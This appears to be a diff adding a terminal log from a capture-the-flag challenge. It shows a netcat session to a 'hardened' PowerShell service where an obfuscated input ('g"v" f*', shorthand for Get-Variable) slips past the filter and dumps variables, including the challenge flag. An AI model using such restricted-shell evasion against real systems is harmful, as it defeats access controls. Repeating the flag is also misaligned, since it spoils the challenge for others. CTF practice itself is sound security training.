@@ -1,0 +1,12 @@
+zenniskayy@ZennisKayy:~$ nc exp.cybergame.sk 7004
+Welcome to SAFEPS, hardened environment.
+echo (g"v" f*)
+echo (g"v" f*)
+
+Name                           Value
+----                           -----
+false                          False
+first                          echo
+FLAG                           SK-CERT{1_l0v3_p0w45h3LLz_h0P3_u2}
+foreach
+FormatEnumerationLimit         4
